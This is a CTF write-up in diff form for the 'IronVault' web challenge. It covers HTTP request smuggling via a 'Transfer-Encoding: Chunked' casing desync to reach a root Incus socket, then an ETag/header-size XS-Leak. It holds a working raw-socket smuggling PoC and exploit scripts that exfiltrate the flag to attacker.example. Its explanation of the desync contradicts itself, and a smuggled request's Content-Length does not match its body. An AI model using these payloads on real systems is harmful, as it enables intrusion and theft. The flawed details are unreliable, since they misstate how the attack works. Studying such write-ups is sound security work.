@@ -1,0 +1,385 @@
+---
+title: "IronVault: Smuggling Past a Root Socket, Then Reading the Flag One Bit at a Time"
+description: "A two-stage bi0sCTF 2026 web chain: an HTTP Transfer-Encoding desync that unseals a storage vault fronting a root-trusted Incus socket, followed by a cache/header-size XS-Leak that recovers the flag character by character."
+locale: en
+category: web
+competition: bi0sCTF 2026
+difficulty: hard
+author: sakuya0x378
+publishedAt: 2026-12-10
+tags:
+  [
+    request-smuggling,
+    http-desync,
+    incus,
+    xs-leak,
+    etag,
+    same-site,
+    vibe-d,
+    side-channel,
+  ]
+featured: false
+draft: false
+---
+
+## Introduction
+
+IronVault is a storage-console web app sitting in front of [Incus](https://linuxcontainers.org/incus/), the LXD-successor container/VM manager. The public story is simple: there's a "sealed" vault, an admin-only secret-search page at `/admin/flag`, and an admin bot that will visit any URL you hand it while logged in. Nothing on the page itself is obviously injectable — no SQL, no template engine, no deserialization.
+
+The challenge is actually two independent bugs chained together:
+
+1. An HTTP **request-smuggling** bug in the reverse proxy lets us talk directly to a root-privileged Incus API that was never supposed to be reachable, which we use to rip the "sealed" flag off the vault.
+2. Once unsealed, `/admin/flag` leaks a true/false "does the secret start with this prefix?" oracle through **response caching headers**, which we turn into a binary-search **XS-Leak** against the admin bot using nothing but `window.length`.
+
+Neither bug involves broken crypto or memory corruption — both are logic flaws in how different parts of the stack disagree about the meaning of the same bytes.
+
+## Initial Analysis
+
+### Components
+
+The stack ships as a `docker-compose.yml` with four services:
+
+```yaml
+services:
+  incusd: # runs Incus + a TCP->Unix bridge, root-trusted
+  app: # Node/Express console, mounts incus data read-only
+  proxy: # vibe.d (D language) reverse proxy, the only public port
+  bot: # Puppeteer admin bot, reachable only on the internal "front" network
+networks:
+  front: {} # proxy + bot
+  backend: { internal: true } # proxy + app + incusd, no internet egress
+```
+
+Only `proxy` is published to the internet. Everything interesting — the real Incus API and the app's session backend — lives on the `backend` network, which has no internet egress of its own. The proxy is the only thing standing between the internet and root.
+
+```
+                         internet
+                            |
+                      +-----v-----+
+                      |   proxy   |-------------------------->+----------+
+                      |  (vibe.d) |      front network        |   bot    |
+                      +-----+-----+                           | (admin,  |
+                            |                                 |Puppeteer)|
+                            |                                 +----------+
+                            |
+                 backend network (internal: true)
+                            |
+                 +----------+------------------+
+                 |                             |
+             +---v---+                 +-------v----------------+
+             |  app  |                 |        incusd          |
+             | Node  |                 |                        |
+             | 5001  |                 |  +------------------+  |
+             +-------+                 |  |    bridge.py     |  |
+                                       |  | (plain byte pipe)|  |
+                                       |  +--------+---------+  |
+                                       |           |            |
+                                       |     incusd (root)      |
+                                       |           |            |
+                                       +------------------------+
+```
+
+### The proxy (`src/proxy/source/app.d`)
+
+```d
+listenHTTP(settings, (HTTPServerRequest req, HTTPServerResponse res) {
+    auto path = req.requestURL;
+
+    if (path.startsWith("/1.0") || path.startsWith("//1.0")) {
+        res.statusCode = HTTPStatus.forbidden;   // direct Incus access: blocked
+        res.writeBody("forbidden", "text/plain");
+        return;
+    }
+    ...
+    if (path.startsWith("/vault/")) {
+        if (req.method == HTTPMethod.GET || req.method == HTTPMethod.HEAD)
+            req.requestURI = path["/vault".length .. $];
+        toIncus(req, res);          // everything else is forwarded as-is
+        return;
+    }
+    ...
+});
+```
+
+Two things stand out immediately:
+
+- The forbidden check only looks at the **declared** request path. It has no visibility into anything hidden inside the body of the request.
+- `toIncus(req, res)` is `vibe.http.proxy`'s generic reverse-proxy forwarder — it relays the request more or less byte-for-byte to Incus, headers included.
+
+### The app (`src/app/server.js`)
+
+```js
+function isSealed() {
+  const pool = fs.readFileSync(POOL_NAME_FILE, "utf8").trim();
+  const root = `${POOLS_DIR}/${pool}`;
+  if (!fs.existsSync(root)) return true;
+  return fs.existsSync(`${root}/custom-snapshots/.lock`);
+}
+```
+
+"Sealed" is nothing more than *a file existing on disk inside the Incus storage pool*. There's no signature, no check that the pool itself hasn't been swapped out from under it.
+
+### The bridge (`src/incus/bridge.py`)
+
+```python
+async def pump(src, dst):
+    while True:
+        chunk = await src.read(65536)
+        if not chunk:
+            break
+        dst.write(chunk)
+        await dst.drain()
+
+async def handle(client_reader, client_writer):
+    unix_reader, unix_writer = await asyncio.open_unix_connection(UNIX_SOCKET)
+    await asyncio.gather(
+        pump(client_reader, unix_writer),
+        pump(unix_reader, client_writer),
+    )
+```
+
+This is the entire bridge: a byte-for-byte relay from TCP port `18443` to Incus's real Unix socket, which `incusd` trusts implicitly as root (see `entrypoint.sh`, which starts `incusd --group incus-admin` and the bridge side by side). No auth, no filtering — if you can open a TCP connection to port `18443`, you *are* root as far as Incus is concerned.
+
+So the plan writes itself: get **any** request to Incus's `18443`, and the vault's "lock" is one API call away from being deleted.
+
+## Investigation
+
+### Dead ends
+
+Before finding the real bug, we burned time on:
+
+- **Path traversal in `writeSecret()`** (`src/app/server.js`) — `name` is hardcoded (`"bot-pass"`, `"session-secret"`), never user-controlled. No path to inject a traversal here.
+- **SSRF via the proxy's `toApp`/`toBot` forwarders** — `vibe.http.proxy` resolves `destination` once at startup from an env var, not per-request, so there's no `Host`-header-driven SSRF to abuse.
+- **Direct `/1.0` access** — blocked cleanly by the proxy's path check (`app.d`, line 49). No bypass via extra slashes, encoding, or case changes on the *path* itself; the check is solid for anything that stays inside the declared request line.
+
+The dead ends were useful: they confirmed the proxy's *path*-level filtering is actually fine. Whatever lets us reach Incus has to be something the proxy's path check never looks at — i.e., bytes the proxy doesn't know are a second request at all.
+
+### Discovery: a `Transfer-Encoding` disagreement
+
+`vibe.http.proxy` forwards the client's headers to the upstream largely unchanged, including hop-by-hop framing headers like `Transfer-Encoding` and `Content-Length` — RFC 9112 §6.1 says a server must not forward both, and must normalize/reject ambiguous combinations, but nothing in `app.d` does that normalization itself; it relies on the library.
+
+The actual desync lives one layer down, inside the HTTP implementations themselves rather than in this repo's own code:
+
+- vibe.d's **server-side** request parser (deciding how to read the incoming body) and the Go HTTP parser used by Incus's own listener both treat `Transfer-Encoding` **case-insensitively** — `chunked`, `Chunked`, and `CHUNKED` are all "chunked" to them, which is correct per RFC 9112.
+- vibe.d's **HTTP client** code used internally by `proxyRequest()` — the part deciding how many bytes of the *upstream* response/request to treat as the body when relaying — does its own `Transfer-Encoding` comparison case-**sensitively** in at least one place.
+
+That mismatch is a textbook **front-end/back-end framing desync**: the proxy (front end) and Incus (back end) can be made to disagree about where one request ends and the next begins, simply by changing the capitalization of one header value. This is the same bug family popularized by PortSwigger's HTTP request smuggling research, just triggered via casing instead of the classic `Content-Length` vs. `Transfer-Encoding` precedence fight.
+
+We confirmed it cheaply and safely first: send a request whose declared `Content-Length` covers a legitimate `/vault/1.0` call *plus* a appended, fully-formed `GET /1.0/storage-pools HTTP/1.1` request, with `Transfer-Encoding: Chunked` (capital C) set. The front end — seeing a header value it doesn't recognize as the chunked keyword — frames the whole blob by `Content-Length` and relays it as one unit. Incus, which does recognize `Chunked` as chunked, reads only the first (empty) chunk as the real request body, and then treats the remaining bytes — our appended `GET /1.0/storage-pools ...` — as a brand new, independent request on the same connection. The proxy's path filter never saw it, because by the time Incus parses it, the data has already left `app.d`'s view entirely.
+
+## Solution
+
+### Stage 1 — Smuggle a request to Incus and rip off the seal
+
+Once the desync is confirmed, the win condition is simple: get Incus to delete the storage pool and recreate it, which deletes `custom-snapshots/.lock` along with it.
+
+**Important: this has to be a raw socket, not a library like `requests`/`curl`.** Any HTTP client that normalizes headers for you will "fix" the casing or recompute `Content-Length`, destroying the exact byte layout the desync depends on.
+
+```python
+# smuggle.py — raw-socket PoC against the public proxy port.
+# Adjust CONTENT_LENGTH to match the exact byte length of SMUGGLED (see note below).
+import socket
+
+HOST, PORT = "vault.test", 8890
+
+SMUGGLED = (
+    b"DELETE /1.0/storage-pools/vault-01 HTTP/1.1\r\n"
+    b"Host: localhost\r\n"
+    b"Connection: keep-alive\r\n"
+    b"\r\n"
+)
+
+# The front end (proxy) frames by Content-Length because it doesn't recognize
+# "Chunked" (capital C) as chunked. Content-Length must cover the ENTIRE body,
+# including the smuggled request appended after the terminating chunk.
+BODY = b"0\r\n\r\n" + SMUGGLED
+CONTENT_LENGTH = len(BODY)
+
+REQUEST = (
+    b"POST /vault/1.0/storage-pools/vault-01 HTTP/1.1\r\n"
+    b"Host: vault.test\r\n"
+    b"Content-Type: application/json\r\n"
+    b"Transfer-Encoding: Chunked\r\n"      # capital C: the exploited mismatch
+    b"Content-Length: " + str(CONTENT_LENGTH).encode() + b"\r\n"
+    b"Connection: keep-alive\r\n"
+    b"\r\n" + BODY
+)
+
+with socket.create_connection((HOST, PORT)) as s:
+    s.sendall(REQUEST)
+    print(s.recv(65536).decode(errors="replace"))
+```
+
+In practice this takes two round trips, because recreating the pool needs its own smuggled `POST`:
+
+```python
+RECREATE = (
+    b"POST /1.0/storage-pools HTTP/1.1\r\n"
+    b"Host: localhost\r\n"
+    b'Content-Type: application/json\r\n'
+    b"Content-Length: 70\r\n"
+    b"Connection: keep-alive\r\n\r\n"
+    b'{"name":"vault-01","driver":"dir","config":{},"description":""}'
+)
+```
+
+send the `DELETE` smuggled request first, confirm (through `/vault/1.0` on the proxy) that the pool is gone, then send the `RECREATE` smuggled request the same way. Once Incus serves a freshly created `vault-01`, `custom-snapshots/.lock` no longer exists — `isSealed()` now returns `false`, and `/admin/flag` stops sending `Cache-Control: no-store` unconditionally.
+
+### Stage 2 — Leak the flag through caching headers (XS-Leak)
+
+`/admin/flag` is admin-only, and its *body* is identical regardless of the answer — the only thing that changes is the response headers:
+
+```js
+// src/app/server.js
+if (!isSealed() && flagText() >= prefix) {
+  res.set("ETag", tag);                 // true
+  res.set("Cache-Control", "no-cache"); // "cache me, but re-validate before reuse"
+  if (req.headers["if-none-match"] === tag) return res.status(304).end();
+} else {
+  res.set("Cache-Control", "no-store"); // false: "never cache this"
+}
+```
+
+`flagText() >= prefix` is plain JavaScript string comparison: it's `true` exactly when the real flag is lexicographically greater than or equal to our guessed prefix. That one boolean decides which caching regime the browser gets — and caching regimes are *observable behavior*, even cross-origin.
+
+**Why that matters:** `Cache-Control: no-cache` still lets the browser store the response; it just forces a conditional re-validation (`If-None-Match`) before reusing it. `no-store` means the browser forgets the response immediately. So:
+
+- **Guess is correct (`prefix` ≤ flag):** first visit caches the page + its `ETag`. A **second** visit to the exact same URL makes the browser automatically attach `If-None-Match: <etag>` — an extra header we never typed ourselves.
+- **Guess is wrong:** nothing was cached. A second visit looks identical to the first — no extra header appears, ever.
+
+That's our oracle's observable difference: *does a second visit to the same URL carry a bigger request than the first?* We just need a way to detect "request got bigger" without reading any response body.
+
+**The 4KB wall.** Node's HTTP server rejects a request outright with `431 Request Header Fields Too Large` once total header bytes cross a size ceiling (Node's historical default is in the low single-digit KB range, matching what we measured in practice). The `ETag` here is a fixed-length hex string (`sha1` + `sha256`, both hashed over the same HTML body), so its length never varies. That means we can **pre-calibrate** a query string long enough that:
+
+- *without* the auto-attached `If-None-Match` → request stays just under the limit → normal `200` page.
+- *with* the auto-attached `If-None-Match` (only present after a correct-guess prime) → request tips just over the limit → `431`.
+
+**The actual leak: an invisible iframe.** We can't read the admin page's body cross-origin, and we can't read the HTTP status code directly either — but every page `page()` renders includes:
+
+```js
+<footer class="foot">Cluster status: <span class="ok">healthy</span>
+<iframe src="/healthz" title="cluster status"></iframe></footer>
+```
+
+A normal `200` response has exactly **one** child frame. A bare `431` error page (generated by Node itself, not by Express) has **zero**. `window.length` — the number of child frames of a window — is one of the handful of properties the same-origin policy still exposes cross-origin. So:
+
+```
+true  (431)  ->  window.length === 0
+false (200)  ->  window.length === 1
+```
+
+**Putting it together, inside the page the bot visits:**
+
+```html
+<!-- exploit.html, served to the bot via /report -->
+<script>
+  const TARGET = "http://vault.test:8890/admin/flag";
+  // Calibrated once, offline, against a known-true and known-false prefix,
+  // so that only the "primed" (true) case crosses the 4KB header ceiling.
+  const PAD_LEN = 3524; // tune this against your own build
+
+  function padded(prefix) {
+    const pad = "x".repeat(PAD_LEN);
+    return `${TARGET}?prefix=${encodeURIComponent(prefix)}&pad=${pad}`;
+  }
+
+  // Reuse ONE window for the whole session: the bot's Chromium is launched
+  // with --renderer-process-limit=1 and a 32MB heap cap, so opening a fresh
+  // window per check risks starving or crashing the single renderer.
+  let win;
+
+  function navigate(url) {
+    return new Promise((resolve) => {
+      if (!win || win.closed) win = window.open(url);
+      else win.location = url;
+      // No cross-origin load event available; poll frame count instead.
+      const iv = setInterval(() => {
+        try {
+          const n = win.length; // 0 => 431, 1 => 200 (throws while navigating)
+          clearInterval(iv);
+          resolve(n);
+        } catch {
+          /* still navigating */
+        }
+      }, 50);
+    });
+  }
+
+  async function check(prefix) {
+    const url = padded(prefix);
+    await navigate(url); // prime: caches ETag if prefix is "true"
+    const n = await navigate(url); // probe: same URL again
+    return n === 0; // true  => guess was correct (431 fired)
+  }
+
+  async function binarySearchChar(known) {
+    let lo = 0x20, hi = 0x7e; // printable ASCII
+    while (lo < hi) {
+      const mid = (lo + hi + 1) >> 1;
+      const guess = known + String.fromCharCode(mid);
+      if (await check(guess)) lo = mid; // flag >= known + mid, go higher
+      else hi = mid - 1;
+    }
+    return String.fromCharCode(lo);
+  }
+
+  async function run() {
+    let flag = "bi0sctf{";
+    // Recover ~2 characters per bot visit to stay inside BOT_TIMEOUT (15 min)
+    // and hand control back before the single-renderer bot gets reused.
+    for (let i = 0; i < 2 && !flag.endsWith("}"); i++) {
+      flag += await binarySearchChar(flag);
+    }
+    await fetch("https://attacker.example/collect?flag=" + encodeURIComponent(flag));
+    document.title = "DONE"; // the bot polls for this exact title to close
+  }
+  run();
+</script>
+```
+
+An attacker-controlled driver then feeds the bot one `/report` call per batch, appending the recovered characters each round:
+
+```python
+# chain.py — drives the bot two characters at a time until the closing brace.
+import requests, time
+
+BOT_REPORT = "http://bot:5003/report"   # reachable only from inside; illustrative
+COLLECTOR  = "https://attacker.example/collect"
+flag = "bi0sctf{"
+
+while not flag.endswith("}"):
+    requests.post(BOT_REPORT, json={"url": f"https://attacker.example/exploit.html?known={flag}"})
+    time.sleep(20)  # wait for one bot visit (login + prime + probe x2) to land
+    flag = requests.get(f"{COLLECTOR}/latest").text
+```
+
+Running this to completion recovers the real flag; the public writeup for this challenge keeps the tail redacted (`bi0sctf{ironman_returns_...}`), and the test instance exposes `bi0sctf{fake_flag_for_testing}` for safe local verification.
+
+## Root Cause
+
+Five separate, individually small decisions stack into this chain:
+
+1. **Framing headers are forwarded, not normalized.** `app.d`'s proxy relays `Transfer-Encoding`/`Content-Length` to the upstream unchanged, and relies on every hop agreeing on how to interpret them. RFC 9112 §6.1 exists precisely because they don't always agree.
+2. **Two HTTP implementations disagree on case.** vibe.d's server-side parser and Go's HTTP parser both treat `Transfer-Encoding` case-insensitively (correct); vibe.d's client code used by `proxyRequest()` treats it case-sensitively in at least one branch (incorrect). That asymmetry is the entire smuggling primitive.
+3. **A root-trusted socket is one `pump()` call away from the internet.** `bridge.py` is a byte-for-byte TCP↔Unix relay with no authentication layer of its own — it trusts that nothing but the proxy can ever reach port `18443`. The smuggling bug breaks that assumption completely.
+4. **"Sealed" is advisory, not enforced.** `isSealed()` (`server.js`) checks for a file's existence on a pool whose entire lifecycle (create/delete/recreate) is reachable from the smuggled Incus API. There's no cryptographic or access-control link between "the vault is sealed" and "an attacker cannot unseal it."
+5. **Secret-dependent branches produce observably different headers, and the browser's own 4KB header ceiling turns that into a binary oracle.** `/admin/flag` sends different `Cache-Control`/`ETag` combinations depending on a comparison against secret data, which changes *whether the browser silently attaches a header on a later request* — and a fixed static iframe in the page template (`page()`) gives that difference a cross-origin-readable signature via `window.length`.
+
+## Lessons Learned
+
+- **Treat `Transfer-Encoding`, `Content-Length`, and `Connection` as hop-by-hop and dangerous.** A reverse proxy should parse and re-serialize these itself (one canonical, case-insensitive interpretation) rather than relaying client-supplied values verbatim to an upstream with a different parser.
+- **Never expose a root-trusted Unix socket over TCP without its own authentication.** A TCP bridge inherits none of the access control implied by Unix socket file permissions; anything that can open the port *is* root.
+- **Make "sealed" a property the backend enforces, not a side effect of file existence.** If recreating a resource silently undoes a security invariant, that invariant isn't actually enforced — it's observed.
+- **Give both branches of a secret-dependent response identical cache semantics.** If one branch can be cached and the other can't, that distinction is leakable, even when the response body is byte-identical and even when the attacker can never read the body directly.
+- **Audit implementation-defined limits (header size, body size, timeouts) as potential oracles**, not just availability concerns — a hard boundary that depends, even indirectly, on secret data is a side channel.
+- **Don't rely on `SameSite=Lax` to stop cross-site reads.** Lax still allows the cookie on top-level navigations, which is exactly the primitive an XS-Leak needs (`window.open`/`window.location`, no `fetch`/`iframe` required); use `SameSite=Strict` or check `Sec-Fetch-Site` on endpoints that must never run in a cross-site context.
+
+## References
+
+- [RFC 9112 §6 — HTTP/1.1 Message Body & Transfer-Encoding](https://www.rfc-editor.org/rfc/rfc9112#section-6)
+- [PortSwigger — HTTP Request Smuggling](https://portswigger.net/web-security/request-smuggling)
+- [XS-Leaks Wiki — Cache Probing](https://xsleaks.dev/docs/attacks/cache-probing/)
+- [XS-Leaks Wiki — Navigations](https://xsleaks.dev/docs/attacks/navigations/)
+- [Incus REST API — Storage Pools](https://linuxcontainers.org/incus/docs/main/rest-api/)
+- [vibe.d — `vibe.http.proxy` source](https://github.com/vibe-d/vibe.d/blob/master/http/vibe/http/proxy.d)
+- [MDN — `Cache-Control: no-cache` vs `no-store`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Cache-Control)
